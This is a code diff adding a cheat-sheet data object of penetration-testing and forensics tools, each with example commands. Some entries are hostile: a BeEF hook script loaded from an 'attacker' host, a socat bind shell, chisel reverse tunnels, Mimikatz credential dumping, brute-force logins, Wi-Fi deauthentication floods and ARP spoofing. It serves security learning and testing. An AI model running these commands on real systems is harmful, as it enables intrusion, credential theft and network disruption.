+'Lynis':[['lynis audit system','full local security audit'],['lynis show profiles','list available scan profiles'],['lynis audit system --quick','faster audit, skips some tests'],['lynis show reports',"show the last report's location"],['lynis update info','check for a newer version'],['lynis audit system --report-file report.dat','save to a specific file']],
+'Searchsploit':[['searchsploit apache 2.4','search for exploits by keyword'],['searchsploit -m 12345','mirror (copy) an exploit by its ID'],['searchsploit -u','update the local Exploit-DB database'],['searchsploit -w apache','show web links for a search instead'],['searchsploit -j apache','output results as JSON'],['searchsploit --nmap scan.xml',"cross-reference an Nmap scan's services"]],
+'SSLscan':[['sslscan target:443','check supported ciphers and protocols'],['sslscan --no-failed target:443','hide ciphers the server rejected'],['sslscan --show-certificate target:443','display the server certificate'],['sslscan --xml=out.xml target:443','save results as XML'],['sslscan --starttls-smtp target:25','check a STARTTLS service']],
+'SSLyze':[['sslyze target:443','run the default set of checks'],['sslyze --regular target:443','standard scan — ciphers, certs, vulns'],['sslyze --heartbleed target:443','test specifically for Heartbleed'],['sslyze --json_out=out.json target:443','save results as JSON'],['sslyze --sni=name.target.com target:443','specify SNI hostname'],['sslyze --certinfo target:443','certificate-chain details only']],
+'testssl.sh':[['testssl.sh target:443','full TLS/SSL test'],['testssl.sh --fast target:443','quicker, reduced test set'],['testssl.sh --vulnerable target:443','check only for known vulnerabilities'],['testssl.sh --protocols target:443','list supported SSL/TLS versions'],['testssl.sh --html target:443 > report.html','save results as HTML'],['testssl.sh --severity HIGH target:443','show only high-severity findings']],
+'WhatWeb':[['whatweb target','basic fingerprint of a site'],['whatweb -a 3 target','aggressive detection mode'],['whatweb -v target','verbose output with plugin details'],['whatweb -i targets.txt','scan a list of sites'],['whatweb --log-json=out.json target','save results as JSON'],['whatweb -p plugin_name target','run with a specific plugin only']],
+'Wafw00f':[['wafw00f target','detect if a WAF is present'],['wafw00f -a target','check every possible WAF, not just the first match'],['wafw00f -l','list all WAFs the tool can detect'],['wafw00f -i targets.txt','scan a list of sites'],['wafw00f -o out.txt target','save results to a file']],
+'Legion':[['legion','launch the GUI'],['Add Host > enter an IP or range','add scan targets on the canvas'],['Right-click a host > Scan','run the configured Nmap and script scan'],['Right-click a service > Brute Force','launch a credential attack'],['Right-click a finding > Screenshot',"capture a web service's page"]],
+'Yersinia':[['yersinia -G','launch the ncurses GUI'],['yersinia dhcp -attack 1','DHCP starvation attack'],['yersinia stp -attack 0','STP root-role claim attack'],['yersinia dtp -attack 0','DTP trunk-negotiation attack'],['yersinia -I','launch the interactive text-mode console']],
+'Burp Suite':[['burpsuite','launch the GUI'],['Proxy > Intercept is on','toggle request interception'],['Right-click a request > Send to Repeater','resend and tweak requests manually'],['Right-click a request > Send to Intruder','automate a brute-force or fuzzing attack'],['Target > Site map','browse captured requests by host'],["Proxy > Options > Import/export CA certificate","install Burp's cert for HTTPS interception"],['java -jar burpsuite_pro.jar','launch from the jar with custom JVM flags']],
+'OWASP ZAP':[['zap.sh','launch the GUI'],['zap.sh -cmd -quickurl http://target -quickout report.html','quick scan from the CLI'],['zap-cli quick-scan --self-contained http://target','scan with the zap-cli wrapper'],['zap.sh -daemon -port 8090','run headless as an API/proxy daemon'],['zap-cli active-scan http://target','run an active scan via the CLI'],['zap-cli report -o report.html -f html','export a report']],
+'WPScan':[['wpscan --url http://target','basic WordPress scan'],['wpscan --url http://target --enumerate u','enumerate usernames'],['wpscan --url http://target --enumerate vp,vt','enumerate vulnerable plugins and themes'],['wpscan --url http://target -P rockyou.txt -U admin','brute-force a login'],['wpscan --url http://target --api-token TOKEN','use the WPVulnDB API for full details'],['wpscan --url http://target --plugins-detection aggressive','thorough plugin detection'],['wpscan --url http://target -o report.txt','save results to a file']],
+'Dirb':[['dirb http://target','scan with the default wordlist'],['dirb http://target /usr/share/wordlists/custom.txt','use a custom wordlist'],['dirb http://target -X .php,.bak','check specific extensions'],['dirb http://target -o out.txt','save results to a file'],['dirb http://target -r',"don't scan recursively"],['dirb http://target -u user:pass','authenticate with basic auth']],
+'DirBuster':[['dirbuster','launch the GUI'],['dirbuster -u http://target -l wordlist.txt','set target and wordlist directly'],['dirbuster -u http://target -l wordlist.txt -e php,txt','add file extensions to check'],['dirbuster -u http://target -t 50','set the number of threads'],['dirbuster -u http://target -r','enable recursive scanning']],
+'ffuf':[['ffuf -u http://target/FUZZ -w wordlist.txt','basic directory fuzzing'],['ffuf -u http://target/FUZZ -w wl.txt -e .php,.bak','fuzz with file extensions'],['ffuf -u http://FUZZ.target.com/ -w subdomains.txt -H "Host: FUZZ.target.com"','vhost fuzzing'],['ffuf -u http://target/ -w wl.txt -mc 200,301,302','match specific status codes'],['ffuf -u http://target/ -w wl.txt -fc 404','filter out a status code'],['ffuf -u http://target/?id=FUZZ -w wl.txt -fs 0','fuzz a parameter, filter by response size'],['ffuf -u http://target/FUZZ -w wl.txt -o out.json -of json','save results as JSON']],
+'Wfuzz':[['wfuzz -c -z file,wordlist.txt http://target/FUZZ','basic directory fuzzing'],['wfuzz -c -z file,wl.txt --hc 404 http://target/FUZZ','hide a status code'],['wfuzz -c -z file,users.txt -z file,pass.txt http://target/login?u=FUZZ&p=FUZ2Z','fuzz two parameters at once'],['wfuzz -c -z file,wl.txt -t 50 http://target/FUZZ','set 50 concurrent threads'],['wfuzz -c -z file,wl.txt --hw 123 http://target/FUZZ','hide responses by word count'],['wfuzz -c -z file,wl.txt -f out.txt http://target/FUZZ','save results to a file']],
+'Commix':[['commix --url="http://target/page?id=1"','test a URL parameter for command injection'],['commix --url="http://target/page?id=1" --batch','run non-interactively with defaults'],['commix --url="http://target/page" --data="user=a&pass=b"','test a POST request'],['commix --url="http://target/page?id=1" --level=3','deeper, more thorough tests'],['commix --url="http://target/page?id=1" --os-shell','try to drop into a shell'],['commix -r request.txt','reuse a request captured from Burp']],
+'Skipfish':[['skipfish -o report_dir http://target','run a scan, save results to a directory'],['skipfish -o report_dir -S dict.wl http://target','use a custom dictionary'],['skipfish -o report_dir -A user:pass http://target','authenticate with HTTP auth'],['skipfish -o report_dir -X /logout http://target','exclude a path from the scan'],['skipfish -o report_dir -m 5 http://target','limit to 5 connections per host']],
+'Wapiti':[['wapiti -u http://target','basic vulnerability scan'],['wapiti -u http://target -m sql,xss','scan for specific vulnerability modules'],['wapiti -u http://target -f html -o report','save an HTML report'],['wapiti -u http://target --auth-user admin --auth-password pass','authenticate before scanning'],['wapiti -u http://target --scope folder',"limit the scan's scope"],['wapiti -u http://target --flush-session','start a fresh scan, ignore saved state']],
+'JoomScan':[['joomscan -u http://target','scan a Joomla site'],['joomscan -u http://target --ec','enumerate installed components'],['joomscan -u http://target -ssl','force HTTPS'],['joomscan --update','update the vulnerability database'],['joomscan -u http://target -r','use a random user agent per request']],
+'DAVTest':[['davtest -url http://target','test a WebDAV server for uploadable file types'],['davtest -url http://target -uploadfile shell.php -uploadloc test.php','upload a specific file'],['davtest -url http://target -auth user:pass','authenticate before testing'],['davtest -url http://target -cleanup','delete files it uploaded afterward'],['davtest -url http://target -move','try moving files after upload to bypass filters']],
+'BeEF':[['beef-xss','start the BeEF server and web UI'],['<script src="http://attacker:3000/hook.js"><\/script>','the hook to plant on a vulnerable page'],['Browser Online tab','select a hooked browser to interact with'],['Commands > Social Engineering > Fake Notification','run a built-in module'],["Commands > Network > Port Scanner","scan the hooked browser's local network"],["Logs tab","review a hooked browser's command history"]],
+'Medusa':[['medusa -h target -u admin -P rockyou.txt -M ssh','SSH brute force'],['medusa -H hosts.txt -U users.txt -P pass.txt -M ftp','multiple hosts and users at once'],['medusa -h target -u admin -P pass.txt -M http -m DIR:/admin','HTTP basic auth on a specific path'],['medusa -h target -u admin -P pass.txt -M smbnt','SMB login brute force'],['medusa -M','list all available modules'],['medusa -h target -u admin -P pass.txt -M ssh -t 4','run 4 parallel threads']],
+'Patator':[['patator ssh_login host=target user=admin password=FILE0 0=rockyou.txt','SSH brute force with a password list'],['patator ftp_login host=target user=admin password=FILE0 0=pass.txt','FTP brute force'],["patator http_fuzz url=http://target/login method=POST body='user=admin&pass=FILE0' 0=pass.txt",'web login form fuzzing'],['patator smtp_login host=target user=FILE0 0=users.txt password=pass','SMTP username enumeration'],['patator mysql_login host=target user=root password=FILE0 0=pass.txt','MySQL brute force'],["patator ssh_login host=target user=admin password=FILE0 0=pass.txt -x ignore:mesg='Authentication failed'",'filter out failed login attempts']],
+'Ncrack':[['ncrack -p 22 target','SSH brute force with default lists'],['ncrack -u admin -P rockyou.txt target -p 3389','RDP with a user and wordlist'],['ncrack --user admin --pass pass.txt target -p 22,23','try multiple ports at once'],['ncrack -iL targets.txt -p 22','scan a list of hosts from a file'],['ncrack -T4 -p 22 target','use a faster timing template'],['ncrack -oN out.txt -p 22 target','save results to a file']],
+'Crunch':[['crunch 6 8 abcdefgh12345 -o wordlist.txt','generate 6-8 char words from a charset'],['crunch 8 8 -t @@@@%%%% -o wordlist.txt','pattern-based generation, letters + digits'],['crunch 4 4 0123456789 -o pins.txt','generate all 4-digit PIN combinations'],['crunch 8 8 -f charset.lst mixalpha -o wordlist.txt','use a predefined charset file'],['crunch 10 10 -p word1 word2 word3','generate permutations of given words']],
+'CeWL':[['cewl http://target -w wordlist.txt',"build a wordlist from a site's content"],['cewl http://target -d 2 -m 5 -w wordlist.txt','crawl 2 levels deep, min word length 5'],['cewl http://target -e -w wordlist.txt','include email addresses found on the site'],['cewl http://target --with-numbers -w wordlist.txt','append numbers to each word too'],['cewl http://target -c -w wordlist.txt','show word counts alongside the list']],
+'CUPP':[['cupp -i','interactive mode, answer questions about the target'],['cupp -w names.txt -o','generate wordlists from a list of names in bulk'],['cupp -l','download common wordlist sources'],['cupp -a','parse an Alecto DB for known default credentials']],
+'hashid':[['hashid 5f4dcc3b5aa765d61d8327deb882cf99',"identify a single hash's likely type"],['hashid -f hashes.txt','identify every hash in a file'],['hashid -m 5f4dcc3b5aa765d61d8327deb882cf99','also show matching Hashcat mode numbers'],['hashid -j 5f4dcc3b5aa765d61d8327deb882cf99','output results as JSON']],
+'Ophcrack':[['ophcrack -g -d tables/ -t vista_free','crack with a specific rainbow table set'],['ophcrack -g -f hashes.txt -d tables/ -t xp_free','load hashes from a file'],['ophcrack-cli -h hashes.txt -t tables/','run entirely from the command line'],['ophcrack -g -d tables/ -o results.txt','save cracked results to a file']],
+'chntpw':[['chntpw -l SAM','list user accounts in a Windows SAM hive'],['chntpw -u Administrator SAM',"edit a specific user's account"],['chntpw -i SAM','interactive mode to blank or change a password'],['chntpw -e SAM','registry editor mode for the hive']],
+'Wordlists':[['ls /usr/share/wordlists/',"see what's installed"],['gunzip /usr/share/wordlists/rockyou.txt.gz','decompress rockyou before first use'],['wc -l /usr/share/wordlists/rockyou.txt','count entries in a list'],['head -n 100 /usr/share/wordlists/rockyou.txt','preview the first 100 entries'],['cat list1.txt list2.txt | sort -u > combined.txt','merge and dedupe two wordlists']],
+'Airgeddon':[['airgeddon','launch the menu-driven interface'],['(menu) Select interface > Enable monitor mode','prepare the adapter'],['(menu) Option 5: Handshake/PMKID tools','capture a handshake or PMKID'],['(menu) Option 7: Evil Twin attacks','set up a rogue access point'],['(menu) Option 9: WPS attacks','menu-driven Reaver, Bully and Pixiewps']],
+'Wifite':[['wifite','auto-detect and attack all nearby networks'],['wifite --wps','target only WPS-enabled networks'],['wifite -i wlan0','specify a wireless interface'],['wifite --dict rockyou.txt','set the wordlist for handshake cracking'],['wifite -c 6','scan on a specific channel only'],['wifite --kill','kill processes that interfere first']],
+'Kismet':[['kismet','launch the server and web UI'],['kismet -c wlan0','specify a capture source'],['kismet_client','launch the older ncurses client'],['kismet -p /tmp','set the output file path'],['kismet --no-ncurses','run headless, UI via the web interface only']],
+'Reaver':[['reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -vv',"attack a target's WPS PIN"],['reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -c 6 -vv','specify the channel'],['reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -d 15','delay 15s between attempts'],['reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -K 1','try the Pixie Dust attack'],['wash -i wlan0mon','scan for nearby WPS-enabled networks first']],
+'Bully':[['bully wlan0mon -b AA:BB:CC:DD:EE:FF',"attack a target's WPS PIN"],['bully wlan0mon -b AA:BB:CC:DD:EE:FF -c 6','specify the channel'],['bully wlan0mon -b AA:BB:CC:DD:EE:FF -v 3','verbose output'],['bully wlan0mon -b AA:BB:CC:DD:EE:FF -d','Pixie Dust / WPS PIN attack mode'],['bully wlan0mon -b AA:BB:CC:DD:EE:FF -S','sequential PIN search']],
+'Pixiewps':[['pixiewps -e PKE -r PKR -s E-S1 -z E-S2 -a AuthKey -n E-Nonce','offline Pixie Dust attack using captured values'],['pixiewps -h','list all accepted parameters'],['reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -K 1 -vv','have Reaver call Pixiewps automatically']],
+'hcxtools':[['hcxpcapngtool -o out.22000 capture.pcapng',"convert a capture to Hashcat's 22000 format"],['hcxpcapngtool --filterlist=bssids.txt capture.pcapng','filter the conversion by a BSSID list'],['hcxhash2cap --pmkid-eapol=out.22000 -c out.cap','convert a hash file into a pcap/cap file'],['hcxpsktool -i wlan0mon','list stations and APs seen live'],['hcxpcapngtool -E essidlist.txt capture.pcapng','extract network names seen']],
+'hcxdumptool':[['hcxdumptool -i wlan0mon -o capture.pcapng','capture handshakes and PMKIDs'],['hcxdumptool -i wlan0mon -o capture.pcapng --enable_status=1','show live status while capturing'],['hcxdumptool -i wlan0mon -o capture.pcapng --filterlist=bssids.txt --filtermode=2','target specific BSSIDs'],['hcxdumptool -i wlan0mon -o capture.pcapng -t 60','stop automatically after 60 seconds']],
+'MDK4':[['mdk4 wlan0mon d','deauthentication flood against nearby clients'],['mdk4 wlan0mon b','beacon flood, fake many visible networks'],['mdk4 wlan0mon a -a AA:BB:CC:DD:EE:FF','authentication DoS against one AP'],['mdk4 wlan0mon p -t AA:BB:CC:DD:EE:FF','probe/SSID bruteforce against hidden networks'],['mdk4 wlan0mon m','exploit Michael countermeasures on TKIP networks']],
+'Fern WiFi Cracker':[['fern-wifi-cracker','launch the GUI'],['Select wireless interface > Scan for Access Points','discover nearby networks'],['Select a WEP network > WEP Attack','automated WEP cracking'],['Select a WPA network > WPA Attack','automated handshake capture and crack'],['Internet Attacks Panel','session hijacking tools against captured traffic']],
+'Wifiphisher':[['wifiphisher','auto-select interfaces and run interactively'],['wifiphisher -i wlan0 -e "FreeWiFi"','clone a specific SSID'],['wifiphisher --essid "FreeWiFi" -p firmware-upgrade','use a specific phishing scenario'],['wifiphisher -i wlan0 -d',"enable deauthentication of the real AP's clients"],['wifiphisher -i wlan0 -nE','skip the Evil Twin, only run the phishing page']],
+'coWPAtty':[['cowpatty -r capture.cap -f wordlist.txt -s SSID','dictionary attack on a handshake'],['cowpatty -r capture.cap -d hashfile -s SSID','use a precomputed hash file'],['genpmk -f wordlist.txt -d hashfile -s SSID','precompute hashes for a specific SSID'],['cowpatty -c -r capture.cap','just check the capture for a valid handshake']],
+'Macchanger':[['macchanger -s wlan0','show the current MAC address'],['macchanger -r wlan0','set a random MAC address'],['macchanger -A wlan0',"set a random MAC from a real vendor's range"],['macchanger -m AA:BB:CC:DD:EE:FF wlan0','set a specific MAC address'],['macchanger -p wlan0','restore the original factory MAC']],
+'Armitage':[['armitage',"launch the GUI, connects to or starts Metasploit's RPC"],['Hosts > Nmap Scan > Quick Scan','scan and import hosts into the GUI'],['Attacks > Find Attacks','suggest matching exploits for discovered hosts'],['Right-click a host > Attack > [exploit]','launch a chosen exploit'],['View > Console','drop into a normal msfconsole session alongside the GUI']],
+'Social-Engineer Toolkit':[['setoolkit','launch the main menu'],['(menu) 1) Social-Engineering Attacks > 2) Website Attack Vectors','clone a login page'],['(menu) 1) Social-Engineering Attacks > 1) Spear-Phishing Attack Vectors','craft a phishing email'],['(menu) 4) Create a Payload and Listener','quick msfvenom + handler combo'],['(menu) 9) Powershell Attack Vectors','generate a PowerShell-based payload']],
+'RouterSploit':[['rsf','launch the interactive console'],['use scanners/autopwn','auto-detect vulnerable modules for a target'],['set target 192.168.1.1','set the target device'],['use exploits/routers/dlink/dlink_hnap_login_bof','select a specific exploit'],['run','execute the loaded module'],['use creds/routers/router_default','try default credentials against the device']],
+'pwntools':[['from pwn import *','import the library in a Python exploit script'],["p = process('./binary')",'run a local binary for testing'],["p = remote('target', 1337)",'connect to a remote challenge or service'],['p.sendline(payload)','send crafted input to the target'],['ROP(elf)','auto-build a return-oriented-programming chain'],['p.interactive()','drop into an interactive shell once exploited']],
+'Ropper':[['ropper --file binary','list all ROP gadgets in a binary'],['ropper --file binary --search "pop rdi"','search for a specific gadget'],['ropper --file binary --chain execve','auto-build an execve chain'],['ropper --file binary --gadgets','extended gadget listing'],['ropper --file binary --imagebase 0x400000','set a custom base address']],
+'GDB':[['gdb ./binary','start debugging a binary'],['gdb -p 1234','attach to a running process by PID'],['break main','set a breakpoint at a function'],['run','start execution, with optional args'],['info registers','show current register values'],['x/20xw $esp','examine memory at the stack pointer']],
+'Wireshark':[['wireshark','launch the GUI'],['wireshark -i wlan0 -k','start capturing immediately on an interface'],['wireshark -r capture.pcap','open a saved capture file'],['Display filter: http','show only HTTP traffic'],['Display filter: ip.addr == 192.168.1.10','show traffic to/from one host'],['Statistics > Conversations','summarize traffic between hosts'],['File > Export Objects > HTTP','pull files out of HTTP traffic']],
+'TShark':[['tshark -i wlan0','capture live traffic to the terminal'],['tshark -r capture.pcap','read a saved capture file'],['tshark -i wlan0 -w out.pcap','capture and save to a file'],['tshark -r capture.pcap -Y "http.request"','filter for HTTP requests'],['tshark -r capture.pcap -T fields -e ip.src -e ip.dst','extract specific fields'],['tshark -i wlan0 -c 100','capture exactly 100 packets then stop']],
+'tcpdump':[['tcpdump -i eth0','capture traffic on an interface'],['tcpdump -i eth0 -w capture.pcap','save the capture to a file'],['tcpdump -r capture.pcap','read a saved capture file'],['tcpdump -i eth0 port 80','capture only traffic on port 80'],['tcpdump -i eth0 host 192.168.1.10','capture only traffic to/from one host'],['tcpdump -i eth0 -nn -X','show packet contents in hex and ASCII']],
+'Bettercap':[['bettercap -iface wlan0','launch the interactive shell on an interface'],['net.probe on','discover hosts on the local network'],['net.sniff on','start sniffing traffic'],['arp.spoof on','perform ARP spoofing against the network'],['http.proxy on','intercept HTTP traffic through a built-in proxy'],['wifi.recon on; wifi.show','scan and list nearby wireless networks']],
+'Ettercap':[['ettercap -G','launch the GUI'],['ettercap -T -q -i eth0 -M arp:remote /192.168.1.1/ /192.168.1.10/','text-mode ARP spoofing MITM'],['ettercap -T -q -M arp // //','ARP spoof the whole subnet'],['ettercap -T -q -i eth0 -P autoadd','load a specific plugin'],['ettercap -T -q -L logfile -M arp:remote /192.168.1.1/ /192.168.1.10/','log sniffed traffic to a file']],
+'Responder':[['responder -I eth0','listen for and poison LLMNR/NBT-NS/mDNS requests'],['responder -I eth0 -A','analyze mode only, no poisoning'],['responder -I eth0 -w','enable the WPAD rogue proxy server'],['responder -I eth0 -v','verbose output'],['cat /usr/share/responder/logs/*.txt','review captured hashes afterward']],
+'dsniff':[['arpspoof -i eth0 -t 192.168.1.10 192.168.1.1',"ARP-spoof a host's gateway"],['dsniff -i eth0','sniff cleartext credentials from traffic'],['urlsnarf -i eth0','log URLs browsed over the network'],['dnsspoof -i eth0','spoof DNS responses to redirect traffic'],['webspy -i eth0 192.168.1.10',"mirror a target's browsing in real time"]],
+'mitmproxy':[['mitmproxy','launch the interactive terminal UI'],['mitmweb','launch the web-based UI'],['mitmdump -w out.flow','capture traffic headlessly to a file'],['mitmproxy -p 8081','listen on a specific port'],['mitmdump -r out.flow','replay a saved capture'],['mitmproxy --mode transparent','run as a transparent proxy']],
+'Scapy':[['scapy','launch the interactive shell'],['IP(dst="192.168.1.10")/ICMP()','craft a packet'],['send(IP(dst="192.168.1.10")/ICMP())','send a crafted packet'],['sr1(IP(dst="192.168.1.10")/ICMP())','send and wait for one reply'],['sniff(iface="eth0", count=10)','capture 10 packets'],['wrpcap("out.pcap", packets)','save captured packets to a file']],
+'Driftnet':[['driftnet -i eth0','capture and display images seen on the network'],['driftnet -i eth0 -d /tmp/images','save captured images to a directory'],['driftnet -i eth0 -m 50','keep at most 50 images at once'],['driftnet -f capture.pcap','extract images from a saved capture file']],
+'tcpreplay':[['tcpreplay -i eth0 capture.pcap','replay a capture onto an interface'],['tcpreplay -i eth0 -t capture.pcap','replay as fast as the interface allows'],['tcpreplay -i eth0 -x 10 capture.pcap','replay at 10x the original speed'],['tcpreplay --loop=5 -i eth0 capture.pcap','replay the capture 5 times'],['tcpprep --auto=bridge -i capture.pcap -o cache.cache','prep a capture for split replay']],
+'Proxychains':[['proxychains nmap -sT target',"run a program's traffic through configured proxies"],['proxychains curl http://target','route a single request through the proxy chain'],['proxychains4 firefox','run a GUI app through the proxy chain'],['nano /etc/proxychains4.conf','edit the list of proxies to chain through'],['proxychains ssh user@target','tunnel an SSH connection through proxies']],
+'NetExec':[['netexec smb 192.168.1.0/24 -u user -p pass','test SMB credentials across a subnet'],['netexec smb target -u user -p pass --shares','list shares on a host'],['netexec smb target -u user -p pass -x "whoami"','execute a command via SMB'],['netexec smb target -u user -p pass --sam','dump local SAM hashes'],['netexec winrm target -u user -p pass','test WinRM credentials'],['netexec ldap target -u user -p pass --users','enumerate AD users via LDAP']],
+'Evil-WinRM':[['evil-winrm -i target -u user -p pass','connect with a password'],['evil-winrm -i target -u user -H hash','connect with an NTLM hash (pass-the-hash)'],['evil-winrm -i target -u user -p pass -s scripts/','load a local scripts folder'],['upload local.exe C:/Temp/local.exe','upload a file to the target'],['download C:/Temp/file.txt local.txt','download a file from the target'],['menu','list loaded PowerShell functions available in the session']],
+'BloodHound':[['bloodhound','launch the GUI, connects to a local Neo4j database'],['sudo neo4j start','start the Neo4j database BloodHound needs'],['bloodhound-python -u user -p pass -d domain.local -c All','collect AD data with the Python collector'],['SharpHound.exe -c All','collect AD data from a domain-joined Windows host'],['Analysis tab > Shortest Paths to Domain Admins','a built-in query to find attack paths'],['Upload Data > drag in the collected files','load collected data into the GUI']],
+'Mimikatz':[['mimikatz.exe','launch the interactive console'],['privilege::debug','elevate the current token for Mimikatz actions'],['sekurlsa::logonpasswords','dump credentials from memory (LSASS)'],['lsadump::sam','dump local SAM password hashes'],['sekurlsa::tickets','dump Kerberos tickets from memory'],['kerberos::ptt ticket.kirbi','pass-the-ticket using a saved ticket']],
+'PowerSploit':[['Import-Module PowerSploit','load the module set in a PowerShell session'],['Invoke-Mimikatz','run Mimikatz functionality purely in memory'],['Get-NetDomain','enumerate basic AD domain info (PowerView)'],['Invoke-ShareFinder','find shares accessible across the domain (PowerView)'],['Find-PotentiallyCrackablePasswords','look for weak-looking password policy settings']],
+'PEASS-ng':[['./linpeas.sh','run the Linux privilege-escalation checker'],['./linpeas.sh -a','run all checks, including slower and noisy ones'],['./linpeas.sh > output.txt','save the full report to a file'],['winpeas.exe','run the Windows privilege-escalation checker'],['winpeas.exe quiet cmd','run a quieter scan, CMD-coloring mode'],['./linpeas.sh -s','stealth mode, skip network-based checks']],
+'Chisel':[['chisel server -p 8000 --reverse','start a reverse-tunnel server on your box'],['chisel client attacker:8000 R:socks','connect from the target, open a SOCKS proxy back'],['chisel server -p 8000','start a plain forward-tunnel server'],['chisel client server:8000 3389:target:3389','forward a local port to a remote service'],['chisel client server:8000 R:8080:127.0.0.1:80','reverse-forward a port back through the tunnel']],
+'sshuttle':[['sshuttle -r user@target 0.0.0.0/0','route all traffic through an SSH host, VPN-style'],['sshuttle -r user@target 192.168.1.0/24','only route traffic for one subnet'],['sshuttle -r user@target 0.0.0.0/0 -x 10.0.0.1','exclude one address from routing'],['sshuttle -r user@target 0.0.0.0/0 --dns','also tunnel DNS queries'],['sshuttle -r user@target 0.0.0.0/0 -D','run in the background as a daemon']],
+'Socat':[['socat TCP-LISTEN:4444,fork TCP:target:80','forward a local port to a remote service'],['socat - TCP:target:4444','connect to a listening port like netcat'],['socat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash','serve a shell to connections'],['socat TCP-LISTEN:443,fork,reuseaddr OPENSSL-LISTEN:443,cert=cert.pem','TLS-wrapped listener'],['socat - UDP:target:53','connect to a UDP service']],
+'smbclient':[['smbclient -L target -U user','list shares on a host'],['smbclient //target/share -U user','connect to a specific share'],['smbclient //target/share -N','connect with a null (anonymous) session'],['smbclient //target/share -U user -c "get file.txt"','download a file non-interactively'],['smbclient //target/share -U user -c "put file.txt"','upload a file non-interactively']],
+'Ghidra':[['ghidraRun','launch the GUI'],['analyzeHeadless /project ProjectName -import binary -postScript script.py','headless analysis plus a script'],['File > Import File','load a binary into a project'],['Auto Analyze','run automated analysis on an imported binary'],['Window > Decompiler','view the decompiled C-like output of a function']],
+'Radare2':[['r2 binary','open a binary for analysis'],['aaa','analyze all — functions, references, etc.'],['afl','list all identified functions'],['pdf @ main','disassemble a specific function'],['iz','list strings found in the binary'],['r2 -d binary','open the binary in debug mode']],
+'Cutter':[['cutter','launch the GUI'],['Open File','load a binary for analysis'],['Analyze',"run automatic analysis, same as radare2's aaa"],['Disassembly/Decompiler panels','view disassembly or decompiled pseudocode'],['Debug mode','step through execution interactively']],
+'Apktool':[['apktool d app.apk',"decode an APK's resources and smali code"],['apktool d app.apk -o output_dir','decode into a specific output directory'],['apktool b output_dir','rebuild an APK from a decoded directory'],['apktool d app.apk -s','skip decoding sources, resources only'],['apktool if framework.apk','install a framework file some APKs need']],
+'jadx':[['jadx app.apk','decompile an APK to Java source'],['jadx -d output_dir app.apk','decompile into a specific directory'],['jadx-gui app.apk','open the APK in the GUI viewer'],['jadx --no-res app.apk','skip resource decoding, Java sources only'],['jadx -e app.apk','export as a Gradle project']],
+'dex2jar':[['d2j-dex2jar.sh app.apk',"convert an APK's DEX code to a JAR file"],['d2j-dex2jar.sh classes.dex -o output.jar','convert a specific DEX file'],['d2j-jar2dex.sh app.jar','convert a JAR back into DEX format']],
+'edb-debugger':[['edb','launch the GUI'],['edb --run ./binary','launch and immediately start debugging a binary'],['edb --attach 1234','attach to a running process by PID'],['Breakpoints panel','set and manage breakpoints'],['Plugins > OpenSSL Helper','assist with reversing cryptographic calls']],
+'YARA':[['yara rule.yar target_file','scan a file against one rule'],['yara -r rule.yar /path/to/dir','scan a directory recursively'],['yara rules.yar target_file -s','show the matching strings too'],['yarGen.py -m samples/ -o rule.yar','auto-generate a rule from sample files'],['yara -C compiled_rules target_file','scan using precompiled rules']],
+'strace':[['strace ./binary','trace all system calls made by a program'],['strace -p 1234','attach and trace a running process'],['strace -e trace=network ./binary','trace only network-related syscalls'],['strace -f ./binary','trace child processes too'],['strace -o out.txt ./binary','save the trace to a file']],
+'ltrace':[['ltrace ./binary','trace library calls made by a program'],['ltrace -p 1234','attach and trace a running process'],['ltrace -e malloc ./binary','trace only calls to a specific function'],['ltrace -c ./binary','summarize call counts and time instead of a full trace'],['ltrace -o out.txt ./binary','save the trace to a file']],
+'UPX':[['upx binary','compress an executable'],['upx -d binary','decompress a UPX-packed executable'],['upx -9 binary','use the highest compression level'],['upx -t binary','test whether a file is UPX-compressed and valid'],['upx -l binary','show info about a packed file']],
+'Autopsy':[['autopsy','launch the GUI'],['New Case','create a case and add a disk image or files as a source'],['Ingest Modules','select which analyses to run (hashing, keyword search, etc.)'],['Timeline','view all file and event activity chronologically'],['Keyword Search','search ingested data for specific terms']],
+'The Sleuth Kit':[['mmls image.dd','show partitions in a disk image'],['fls -r image.dd','recursively list files and directories in an image'],['icat image.dd 1234 > out.txt','extract a file by its inode number'],['fsstat image.dd','show filesystem details of an image'],['tsk_recover image.dd output_dir','recover all files from an image']],
+'Foremost':[['foremost -i image.dd -o output_dir','carve files from a disk image'],['foremost -t jpg,pdf -i image.dd -o output_dir','carve only specific file types'],['foremost -v -i image.dd -o output_dir','verbose output while carving'],['foremost -q -i image.dd -o output_dir','quick mode, faster but less thorough']],
+'Scalpel':[['scalpel image.dd -o output_dir','carve files using the default config'],['nano /etc/scalpel/scalpel.conf','enable the file types you want to carve first'],['scalpel -c custom.conf image.dd -o output_dir','use a custom config file']],
+'PhotoRec':[['photorec','launch the interactive recovery tool'],['photorec /log image.dd','run with logging enabled on a disk image'],['(interactive) partition > file types > destination','guided recovery workflow'],['qphotorec','launch the GUI version']],
+'bulk_extractor':[['bulk_extractor -o output_dir image.dd','scan an image for emails, URLs, card numbers, etc.'],['bulk_extractor -x all -e email -o output_dir image.dd','run only the email scanner'],['bulk_extractor -R -o output_dir directory/','recursively scan a directory of files'],['bulk_extractor -o output_dir -S exif_counters=1 image.dd','enable extra EXIF counting']],
+'ExifTool':[['exiftool file.jpg','show all metadata in a file'],['exiftool -gps:all file.jpg','show only GPS-related metadata'],['exiftool -all= file.jpg','strip all metadata from a file'],['exiftool -r directory/','process every file in a directory recursively'],['exiftool -Comment="note" file.jpg','write a specific metadata field']],
+'Steghide':[['steghide embed -cf cover.jpg -ef secret.txt','hide a file inside a cover image'],['steghide extract -sf cover.jpg','extract a hidden file from an image'],['steghide info cover.jpg','check whether a file likely contains hidden data'],['steghide embed -cf cover.jpg -ef secret.txt -p password','use a passphrase']],
+'Stegseek':[['stegseek cover.jpg rockyou.txt','crack a steghide passphrase with a wordlist'],['stegseek cover.jpg rockyou.txt -xf extracted.txt',"save the recovered file's contents"],['stegseek --seed 1000 cover.jpg wordlist.txt','resume a previous cracking attempt']],
+'Guymager':[['guymager','launch the GUI'],['Right-click a device > Acquire image','start forensic imaging of a drive'],['Set hash calculation (MD5/SHA-256)','verify integrity during acquisition'],['Choose EWF/dd/AFF output format','select the image format to create']],
